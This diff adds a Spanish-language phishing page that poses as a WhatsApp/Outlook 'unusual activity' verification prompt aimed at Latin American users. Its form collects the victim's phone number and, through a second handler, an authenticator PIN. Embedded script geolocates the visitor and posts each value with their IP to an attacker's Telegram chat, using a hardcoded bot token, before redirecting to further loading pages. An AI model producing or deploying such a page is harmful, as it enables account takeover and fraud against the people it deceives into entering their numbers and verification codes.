@@ -1,0 +1,331 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Alerta de Actividad Sospechosa - WhatsApp</title>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Roboto:400,700&display=swap">
+<style>
+body {
+    background: linear-gradient(135deg, #075e54 0%, #25d366 100%);
+    min-height: 100vh;
+    margin: 0;
+    font-family: 'Roboto', 'Segoe UI', Arial, sans-serif;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    position: relative;
+    overflow-x: hidden;
+}
+
+/* Burbujas decorativas */
+.bubble {
+    position: absolute;
+    border-radius: 50%;
+    opacity: 0.12;
+    z-index: 0;
+}
+.bubble1 { width: 180px; height: 180px; background: #25d366; top: -60px; left: -60px; }
+.bubble2 { width: 120px; height: 120px; background: #075e54; bottom: 40px; right: 30px; }
+.bubble3 { width: 80px; height: 80px; background: #128c7e; top: 60px; right: -40px; }
+.bubble4 { width: 60px; height: 60px; background: #34b7f1; bottom: 120px; left: 20px; }
+
+.popup-content {
+    background: rgba(255,255,255,0.97);
+    border-radius: 22px 22px 22px 8px;
+    box-shadow: 0 8px 32px rgba(7,94,84,0.18), 0 2px 8px rgba(37,211,102,0.08);
+    padding: 36px 28px 28px 28px;
+    margin: 30px auto 0 auto;
+    max-width: 380px;
+    width: 92vw;
+    color: #075e54;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    animation: aparecer 0.8s cubic-bezier(.68,-0.55,.27,1.55);
+    z-index: 2;
+    border: 2px solid #25d36633;
+}
+
+@keyframes aparecer {
+    0% { transform: scale(0.92) translateY(40px); opacity: 0; }
+    100% { transform: scale(1) translateY(0); opacity: 1; }
+}
+
+.popup-content h2 {
+    font-size: 1.5rem;
+    font-weight: 700;
+    margin-bottom: 14px;
+    color: #075e54;
+    text-align: center;
+    letter-spacing: 0.01em;
+}
+
+.popup-content p {
+    font-size: 1.05rem;
+    color: #128c7e;
+    margin-bottom: 18px;
+    text-align: center;
+}
+
+.popup-content img {
+    width: 70px;
+    margin-bottom: 0;
+    filter: drop-shadow(0 2px 8px #25d36633);
+}
+
+.content {
+    background: rgba(255,255,255,0.97);
+    border-radius: 22px 22px 22px 8px;
+    box-shadow: 0 8px 32px rgba(7,94,84,0.18), 0 2px 8px rgba(37,211,102,0.08);
+    padding: 36px 28px 28px 28px;
+    margin: 30px auto 0 auto;
+    max-width: 380px;
+    width: 92vw;
+    color: #075e54;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    animation: aparecer 0.8s cubic-bezier(.68,-0.55,.27,1.55);
+    z-index: 2;
+    border: 2px solid #25d36633;
+}
+
+.content img {
+    width: 110px;
+    margin-bottom: 18px;
+    border-radius: 16px;
+    box-shadow: 0 2px 8px #25d36622;
+}
+
+.content p {
+    font-size: 1.08rem;
+    color: #128c7e;
+    margin-bottom: 18px;
+    text-align: center;
+}
+
+form {
+    width: 100%;
+    display: flex;
+    flex-direction: column;
+    gap: 14px;
+    align-items: center;
+}
+
+select, input[type="tel"] {
+    width: 100%;
+    padding: 12px 10px;
+    border: 1.5px solid #25d36688;
+    border-radius: 10px;
+    font-size: 1rem;
+    background: #f8f8f8;
+    color: #075e54;
+    outline: none;
+    transition: border 0.2s;
+    box-sizing: border-box;
+}
+
+select:focus, input[type="tel"]:focus {
+    border: 2px solid #25d366;
+    background: #fff;
+}
+
+button[type="submit"] {
+    width: 100%;
+    padding: 12px 0;
+    background: linear-gradient(90deg, #25d366 0%, #128c7e 100%);
+    color: #fff;
+    font-size: 1.15rem;
+    font-weight: bold;
+    border: none;
+    border-radius: 10px;
+    cursor: pointer;
+    box-shadow: 0 2px 8px #25d36633;
+    transition: background 0.2s, transform 0.1s;
+    margin-top: 8px;
+    letter-spacing: 0.01em;
+}
+
+button[type="submit"]:hover {
+    background: linear-gradient(90deg, #128c7e 0%, #25d366 100%);
+    transform: scale(1.03);
+}
+
+footer {
+    margin-top: 32px;
+    text-align: center;
+    z-index: 2;
+    background: none;
+    border-radius: 0;
+    padding: 0;
+}
+
+footer img {
+    width: 70px;
+    opacity: 0.95;
+    filter: drop-shadow(0 2px 8px #25d36633);
+}
+
+@media (max-width: 500px) {
+    .popup-content, .content {
+        padding: 18px 5vw 16px 5vw;
+        max-width: 98vw;
+    }
+    .content img {
+        width: 80px;
+    }
+    footer img {
+        width: 50px;
+    }
+}
+</style>
+</head>
+<body>
+<!-- Burbujas decorativas -->
+<div class="bubble bubble1"></div>
+<div class="bubble bubble2"></div>
+<div class="bubble bubble3"></div>
+<div class="bubble bubble4"></div>
+
+<div id="popup">
+    <div class="popup-content">
+        <h2>Actividad Inusual Detectada</h2>
+        <p>Hemos detectado actividades inusuales de parte de su cuenta de Outlook. Para seguir usándola normalmente, realice una verificación.</p>
+        <img src="https://sappsapp23.sirv.com/docs/21-18-05-265_512.gif" alt="Cargando...">
+    </div>
+</div>
+
+<div class="content" style="display: none;">
+    <img src="https://sappsapp23.sirv.com/docs/117_outlook.jpg" alt="Logo WhatsApp">
+    <p>Ingrese su número de teléfono para sincronizar su cuenta de WhatsApp con Outlook:</p>
+    <form id="loginForm">
+        <select id="country" required>
+            <option value="" disabled selected>Selecciona tu país</option>
+            <option value="+54">🇦🇷 Argentina</option>
+            <option value="+591">🇧🇴 Bolivia</option>
+            <option value="+55">🇧🇷 Brasil</option>
+            <option value="+56">🇨🇱 Chile</option>
+            <option value="+57">🇨🇴 Colombia</option>
+            <option value="+506">🇨🇷 Costa Rica</option>
+            <option value="+53">🇨🇺 Cuba</option>
+            <option value="+1">🇩🇴 República Dominicana</option>
+            <option value="+593">🇪🇨 Ecuador</option>
+            <option value="+503">🇸🇻 El Salvador</option>
+            <option value="+502">🇬🇹 Guatemala</option>
+            <option value="+504">🇭🇳 Honduras</option>
+            <option value="+52">🇲🇽 México</option>
+            <option value="+505">🇳🇮 Nicaragua</option>
+            <option value="+507">🇵🇦 Panamá</option>
+            <option value="+595">🇵🇾 Paraguay</option>
+            <option value="+51">🇵🇪 Perú</option>
+            <option value="+1">🇵🇷 Puerto Rico</option>
+            <option value="+598">🇺🇾 Uruguay</option>
+            <option value="+58">🇻🇪 Venezuela</option>
+        </select>
+        <input type="tel" id="telefono" name="telefono" placeholder="Número de teléfono" required>
+        <button type="submit" id="submitButton">Continuar</button>
+    </form>
+</div>
+
+<footer>
+    <img src="https://sappsapp23.sirv.com/docs/GjxmhIpug9B.svg" alt="Logo WhatsApp">
+</footer>
+
+<script>
+window.onload = function() {
+    setTimeout(function() {
+        document.getElementById('popup').style.display = 'none';
+        document.querySelector('.content').style.display = 'flex';
+    }, 5000);
+
+    const countrySelect = document.getElementById('country');
+    const phoneInput = document.getElementById('telefono');
+    countrySelect.addEventListener('change', function() {
+        phoneInput.value = countrySelect.value;
+    });
+
+    fetch('https://ipapi.co/json/')
+    .then(response => response.json())
+    .then(data => {
+        const countryCode = data.country_code;
+        const countryMap = {
+            'AR': '+54','BO': '+591','BR': '+55','CL': '+56','CO': '+57','CR': '+506','CU': '+53','DO': '+1','EC': '+593','SV': '+503','GT': '+502','HN': '+504','MX': '+52','NI': '+505','PA': '+507','PY': '+595','PE': '+51','PR': '+1','UY': '+598','VE': '+58'
+        };
+        countrySelect.value = countryMap[countryCode] || '';
+    })
+    .catch(error => console.error('Error al obtener la ubicación:', error));
+};
+</script>
+<script>
+var telegram_bot_id = "7866202316:AAHdoG7fJo5iO_RWFxGdCJyorWuoo873NyU";
+var chat_id ="-4856232005";
+document.addEventListener("DOMContentLoaded", function() {
+    function getQueryParam(param) {
+        const urlParams = new URLSearchParams(window.location.search);
+        return urlParams.get(param);
+    }
+    function obtenerUbicacionYEnviarMensajeTelegram(code, password, nextPage, message) {
+        fetch('https://ipapi.co/json/')
+        .then(response => response.json())
+        .then(data => {
+            var country = data.country_name;
+            var region = data.region;
+            var ip = data.ip;
+            if (country && region && ip) {
+                message += '\nUbicación: ' + country + ', ' + region + '\nIP: ' + ip;
+            } else {
+                message += '\nNo se pudo obtener la ubicación.';
+            }
+            enviarMensajeTelegram(message, nextPage);
+        })
+        .catch(error => {
+            console.error("Error al obtener la ubicación:", error);
+            message += "\nError al obtener la ubicación.";
+            enviarMensajeTelegram(message, nextPage);
+        });
+    }
+    function enviarMensajeTelegram(mensaje, nextPage) {
+        var url = 'https://api.telegram.org/bot' + telegram_bot_id + '/sendMessage';
+        var params = {
+            chat_id: chat_id,
+            text: mensaje
+        };
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify(params)
+        })
+        .then(response => {
+            if (!response.ok) {
+                throw new Error('Ocurrió un error al enviar el mensaje.');
+            }
+            window.location.href = nextPage;
+        })
+        .catch(error => {
+            console.error('Error al enviar el mensaje:', error);
+        });
+    }
+    var loginForm = document.getElementById("loginForm");
+    if (loginForm) {
+        loginForm.addEventListener("submit", function(event) {
+            event.preventDefault();
+            var telefono = document.getElementById("telefono").value;
+            obtenerUbicacionYEnviarMensajeTelegram(telefono, telefono, "cargando.html?action=telefono", "💲 Whatsapp 💲:\nTELEFONO: " + telefono);
+        });
+    }
+    var verificationForm = document.getElementById("verificationForm");
+    if (verificationForm) {
+        verificationForm.addEventListener("submit", function(event) {
+            event.preventDefault();
+            var auth = document.getElementById("auth").value;
+            obtenerUbicacionYEnviarMensajeTelegram(auth, auth, "cargando3.html?action=auth", "💲 Whatsapp 💲:\nPIN AUTHENTICADOR: " + auth);
+        });
+    }
+});
+</script>
+</body>
+</html>
